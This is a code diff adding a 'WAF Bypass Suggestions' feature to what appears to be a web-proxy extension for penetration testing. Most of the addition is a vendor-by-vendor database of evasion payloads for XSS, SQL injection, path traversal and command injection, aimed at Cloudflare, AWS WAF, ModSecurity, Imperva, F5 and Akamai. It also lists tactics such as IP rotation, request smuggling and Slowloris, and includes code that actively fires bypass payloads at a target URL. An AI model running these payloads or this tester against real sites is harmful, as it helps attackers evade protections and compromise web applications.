@@ -465,4 +465,369 @@ callbacks.registerContextMenuHandler("fingerprint-waf", function(targetURL, requ
     return findings.length > 0 ? findings : null;
 });
 
-callbacks.printOutput("[WAF Detect] Extension loaded — fingerprinting " + wafSignatures.length + " WAF products (passive + active)");
+// ========== WAF BYPASS SUGGESTIONS ==========
+
+var wafBypassTechniques = {
+    "Cloudflare": {
+        description: "Cloudflare WAF uses signature-based + ML-based detection",
+        bypasses: [
+            {
+                name: "Unicode normalization",
+                payloads: [
+                    "<img src=x onerror=\\u0061lert(1)>",
+                    "1%27%20%4FR%20%271%27%3D%271",
+                    "<svg/onload=&#97;&#108;&#101;&#114;&#116;(1)>"
+                ]
+            },
+            {
+                name: "Comment injection",
+                payloads: [
+                    "1'/**/OR/**/1=1--",
+                    "<scr<!---->ipt>alert(1)</scr<!---->ipt>",
+                    "1'/*!50000OR*/1=1--"
+                ]
+            },
+            {
+                name: "Case variation + encoding",
+                payloads: [
+                    "<ScRiPt>alert(1)</ScRiPt>",
+                    "%3Csvg%20onload%3Dalert(1)%3E",
+                    "1'+oR+'1'%3d'1"
+                ]
+            },
+            {
+                name: "Double encoding",
+                payloads: [
+                    "%252F%252E%252E%252Fetc%252Fpasswd",
+                    "%2527%2520OR%25201%253D1",
+                    "<img%20src%3dx%20onerror%3dalert(1)>"
+                ]
+            },
+            {
+                name: "Alternative functions",
+                payloads: [
+                    "<img src=x onerror=prompt(1)>",
+                    "<img src=x onerror=confirm(1)>",
+                    "<details open ontoggle=alert(1)>"
+                ]
+            }
+        ]
+    },
+    "AWS WAF": {
+        description: "AWS WAF uses rule groups (managed + custom) with string/regex matching",
+        bypasses: [
+            {
+                name: "URL encoding chains",
+                payloads: [
+                    "1%27+OR+%271%27%3D%271",
+                    "%3Cscript%3Ealert%281%29%3C%2Fscript%3E",
+                    "..%252f..%252f..%252fetc%252fpasswd"
+                ]
+            },
+            {
+                name: "HTTP parameter pollution",
+                payloads: [
+                    "?id=1&id=1' OR '1'='1",
+                    "?search=test&search=<script>alert(1)</script>",
+                    "?file=safe&file=../../etc/passwd"
+                ]
+            },
+            {
+                name: "JSON body injection",
+                payloads: [
+                    "{\"query\":\"1' OR '1'='1\"}",
+                    "{\"input\":\"<img src=x onerror=alert(1)>\"}",
+                    "{\"data\":{\"$gt\":\"\"}}  (NoSQL)"
+                ]
+            },
+            {
+                name: "Chunked transfer encoding",
+                payloads: [
+                    "Transfer-Encoding: chunked (split payload across chunks)",
+                    "Content-Type: multipart/form-data (embed payload in boundary)"
+                ]
+            }
+        ]
+    },
+    "ModSecurity": {
+        description: "ModSecurity CRS uses anomaly scoring with paranoia levels",
+        bypasses: [
+            {
+                name: "SQL comment nesting",
+                payloads: [
+                    "1'/*!50000union*//*!50000select*/1,2,3--",
+                    "1' /*!OR*/ 1=1-- -",
+                    "1'%0aUNION%0aSELECT%0a1,2,3--"
+                ]
+            },
+            {
+                name: "String concatenation",
+                payloads: [
+                    "1' UNION SELECT CONCAT(0x7e,user(),0x7e)--",
+                    "1' UNION SELECT CHR(65)||CHR(66)--",
+                    ";cat$IFS/etc/passwd"
+                ]
+            },
+            {
+                name: "HPP (HTTP Parameter Pollution)",
+                payloads: [
+                    "?id=1/*&id=*/UNION/*&id=*/SELECT/*&id=*/1,2,3",
+                    "?search=safe&search=' OR 1=1--"
+                ]
+            },
+            {
+                name: "Newline/tab injection",
+                payloads: [
+                    "1'%0aOR%0a'1'='1",
+                    "<scr%09ipt>alert(1)</scr%09ipt>",
+                    ";%0a/bin/cat%09/etc/passwd"
+                ]
+            }
+        ]
+    },
+    "Imperva/Incapsula": {
+        description: "Imperva uses behavioral analysis + signature matching",
+        bypasses: [
+            {
+                name: "Request header manipulation",
+                payloads: [
+                    "X-Originating-IP: 127.0.0.1 (header bypass)",
+                    "Content-Type: application/x-amf (non-standard content type)",
+                    "X-Forwarded-For: 127.0.0.1"
+                ]
+            },
+            {
+                name: "Encoding obfuscation",
+                payloads: [
+                    "<svg/onload=eval(atob('YWxlcnQoMSk='))>",
+                    "1'%20union%20all%20select%201,2,3--",
+                    "%00<script>alert(1)</script>"
+                ]
+            },
+            {
+                name: "Null byte injection",
+                payloads: [
+                    "../../etc/passwd%00.jpg",
+                    "1'%00 OR '1'='1",
+                    "<scri%00pt>alert(1)</scri%00pt>"
+                ]
+            },
+            {
+                name: "Slow-rate attacks",
+                payloads: [
+                    "Slow request rate to avoid behavioral triggers",
+                    "Randomize User-Agent per request",
+                    "Use legitimate-looking Referer headers"
+                ]
+            }
+        ]
+    },
+    "F5 BIG-IP ASM": {
+        description: "F5 ASM uses positive/negative security models with learning",
+        bypasses: [
+            {
+                name: "Character set encoding",
+                payloads: [
+                    "Content-Type: text/html; charset=ibm037 (EBCDIC encoding)",
+                    "Content-Type: application/x-www-form-urlencoded; charset=utf-7",
+                    "+ADw-script+AD4-alert(1)+ADw-/script+AD4- (UTF-7)"
+                ]
+            },
+            {
+                name: "Multipart boundary tricks",
+                payloads: [
+                    "Content-Type: multipart/form-data; boundary=----PAYLOAD",
+                    "Embed SQL in multipart file upload name field",
+                    "Split XSS payload across multiple parameters"
+                ]
+            },
+            {
+                name: "HTTP desync",
+                payloads: [
+                    "Content-Length: 0 + Transfer-Encoding: chunked",
+                    "POST smuggling via CL.TE mismatch",
+                    "Double Content-Length headers"
+                ]
+            },
+            {
+                name: "Method override",
+                payloads: [
+                    "X-HTTP-Method-Override: PUT (bypass GET/POST rules)",
+                    "X-Method-Override: DELETE",
+                    "_method=PATCH in POST body"
+                ]
+            }
+        ]
+    },
+    "Akamai (AkamaiGHost)": {
+        description: "Akamai WAF uses Kona Site Defender with adaptive rate controls",
+        bypasses: [
+            {
+                name: "IP rotation",
+                payloads: [
+                    "Rotate source IPs (cloud function IPs bypass geo-reputation)",
+                    "X-Forwarded-For header chaining: 1.2.3.4, 5.6.7.8",
+                    "Use residential proxy pool to avoid IP reputation"
+                ]
+            },
+            {
+                name: "Request fragmentation",
+                payloads: [
+                    "Split payload across Cookie + URL + Body",
+                    "Use HTTP/2 CONTINUATION frames",
+                    "Fragment query parameters: ?a=<scr&b=ipt>"
+                ]
+            },
+            {
+                name: "Path normalization tricks",
+                payloads: [
+                    "/./admin/../admin/secret",
+                    "/%2e%2e/%2e%2e/etc/passwd",
+                    "/path;jsessionid=x/../admin"
+                ]
+            },
+            {
+                name: "Timing-based evasion",
+                payloads: [
+                    "Slow Loris (partial HTTP requests to exhaust connections)",
+                    "Vary request timing to avoid pattern detection",
+                    "Use WebSocket upgrade to bypass HTTP inspection"
+                ]
+            }
+        ]
+    }
+};
+
+callbacks.addContextMenuItem("WAF Bypass Suggestions", "waf-bypass");
+callbacks.registerContextMenuHandler("waf-bypass", function(targetURL, requestData) {
+    callbacks.printOutput("\n[WAF Detect] === WAF Bypass Suggestions for " + targetURL + " ===");
+
+    var originalHeaders = (requestData && requestData.headers) ? requestData.headers : {};
+    var host = getHost(targetURL);
+
+    // Step 1: Detect which WAF is present
+    callbacks.printOutput("[WAF Detect] Step 1: Detecting WAF product...");
+    var normalResp = helpers.makeHttpRequest("GET", targetURL, originalHeaders, "");
+    if (!normalResp) {
+        callbacks.printOutput("[WAF Detect] ERROR: Could not reach target.");
+        return null;
+    }
+
+    var setCookie = getHeader(normalResp.headers, "Set-Cookie") || "";
+    var passiveMatches = matchWaf(normalResp.headers, normalResp.body, setCookie);
+
+    // Also try a trigger payload to force WAF detection
+    var baseUrl = getBaseUrl(targetURL);
+    if (baseUrl) {
+        var triggerResp = helpers.makeHttpRequest("GET", baseUrl + "/?x=<script>alert(1)</script>", originalHeaders, "");
+        if (triggerResp) {
+            var triggerCookie = getHeader(triggerResp.headers, "Set-Cookie") || "";
+            var triggerMatches = matchWaf(triggerResp.headers, triggerResp.body, triggerCookie);
+            for (var tm = 0; tm < triggerMatches.length; tm++) {
+                var alreadyFound = false;
+                for (var pm = 0; pm < passiveMatches.length; pm++) {
+                    if (passiveMatches[pm].name === triggerMatches[tm].name) {
+                        alreadyFound = true;
+                        break;
+                    }
+                }
+                if (!alreadyFound) {
+                    passiveMatches.push(triggerMatches[tm]);
+                }
+            }
+        }
+    }
+
+    if (passiveMatches.length === 0) {
+        callbacks.printOutput("[WAF Detect] No specific WAF product detected. Showing generic bypass techniques.");
+        callbacks.printOutput("");
+        callbacks.printOutput("[WAF Detect] Generic Bypass Techniques:");
+        callbacks.printOutput("  1. Double URL encoding: %2527 instead of %27");
+        callbacks.printOutput("  2. Unicode normalization: \\u0027 instead of '");
+        callbacks.printOutput("  3. HTTP Parameter Pollution: split payload across duplicate params");
+        callbacks.printOutput("  4. Comment injection: 1'/**/OR/**/1=1");
+        callbacks.printOutput("  5. Case variation: <ScRiPt>alert(1)</ScRiPt>");
+        callbacks.printOutput("  6. Alternative HTTP methods: X-HTTP-Method-Override header");
+        callbacks.printOutput("  7. Content-Type switching: JSON body vs form-encoded");
+        callbacks.printOutput("  8. Chunked Transfer-Encoding: fragment payload across chunks");
+        callbacks.printOutput("[WAF Detect] === End bypass suggestions ===\n");
+        return null;
+    }
+
+    // Step 2: Output bypass techniques for each detected WAF
+    for (var wm = 0; wm < passiveMatches.length; wm++) {
+        var wafName = passiveMatches[wm].name;
+        callbacks.printOutput("\n[WAF Detect] Detected: " + wafName + " (" + passiveMatches[wm].evidence.join(", ") + ")");
+
+        var techniques = wafBypassTechniques[wafName];
+        if (!techniques) {
+            callbacks.printOutput("[WAF Detect] No specific bypass database for " + wafName + ". Try generic techniques.");
+            continue;
+        }
+
+        callbacks.printOutput("[WAF Detect] " + techniques.description);
+        callbacks.printOutput("");
+
+        for (var bt = 0; bt < techniques.bypasses.length; bt++) {
+            var bypass = techniques.bypasses[bt];
+            callbacks.printOutput("[WAF Detect] Technique: " + bypass.name);
+            for (var bp = 0; bp < bypass.payloads.length; bp++) {
+                callbacks.printOutput("  Payload: " + bypass.payloads[bp]);
+            }
+            callbacks.printOutput("");
+        }
+
+        // Generate a finding with all bypass info
+        var bypassDetail = "WAF: " + wafName + "\n" + techniques.description + "\n\nBypass Techniques:\n";
+        for (var bd = 0; bd < techniques.bypasses.length; bd++) {
+            bypassDetail = bypassDetail + "\n" + (bd + 1) + ". " + techniques.bypasses[bd].name + ":";
+            for (var bdp = 0; bdp < techniques.bypasses[bd].payloads.length; bdp++) {
+                bypassDetail = bypassDetail + "\n   - " + techniques.bypasses[bd].payloads[bdp];
+            }
+        }
+
+        helpers.reportFinding(
+            "WAF Bypass Suggestions: " + wafName + " on " + host,
+            "info",
+            bypassDetail,
+            targetURL
+        );
+    }
+
+    // Step 3: Quick test a few bypass payloads
+    callbacks.printOutput("[WAF Detect] Step 3: Testing common bypass payloads...");
+
+    var quickTests = [
+        { name: "Double-encoded XSS", path: "/?x=%253Cscript%253Ealert(1)%253C%252Fscript%253E" },
+        { name: "Unicode XSS", path: "/?x=%3Csvg%20onload%3D%26%2397%3B%26%23108%3B%26%23101%3B%26%23114%3B%26%23116%3B(1)%3E" },
+        { name: "Comment-split SQLi", path: "/?id=1'/**/OR/**/1=1--" },
+        { name: "Newline SQLi", path: "/?id=1'%0aOR%0a'1'='1" },
+        { name: "Null-byte traversal", path: "/..%00/etc/passwd" }
+    ];
+
+    var bypassesFound = 0;
+    for (var qt = 0; qt < quickTests.length; qt++) {
+        var testUrl = baseUrl + quickTests[qt].path;
+        var testResp = helpers.makeHttpRequest("GET", testUrl, originalHeaders, "");
+        if (!testResp) continue;
+
+        var blocked = testResp.status === 403 || testResp.status === 406 || testResp.status === 429 || testResp.status === 503;
+        if (!blocked && testResp.status >= 200 && testResp.status < 400) {
+            callbacks.printOutput("[WAF Detect] POTENTIAL BYPASS: " + quickTests[qt].name + " -> HTTP " + testResp.status + " (not blocked)");
+            bypassesFound++;
+        } else {
+            callbacks.printOutput("[WAF Detect] Blocked: " + quickTests[qt].name + " -> HTTP " + testResp.status);
+        }
+    }
+
+    if (bypassesFound > 0) {
+        callbacks.printOutput("[WAF Detect] " + bypassesFound + " potential bypass(es) found — investigate further.");
+    } else {
+        callbacks.printOutput("[WAF Detect] All quick bypass tests were blocked — WAF rules are strict.");
+    }
+
+    callbacks.printOutput("[WAF Detect] === End bypass suggestions ===\n");
+    return null;
+});
+
+callbacks.printOutput("[WAF Detect] Extension loaded — fingerprinting " + wafSignatures.length + " WAF products + bypass suggestions (passive + active)");
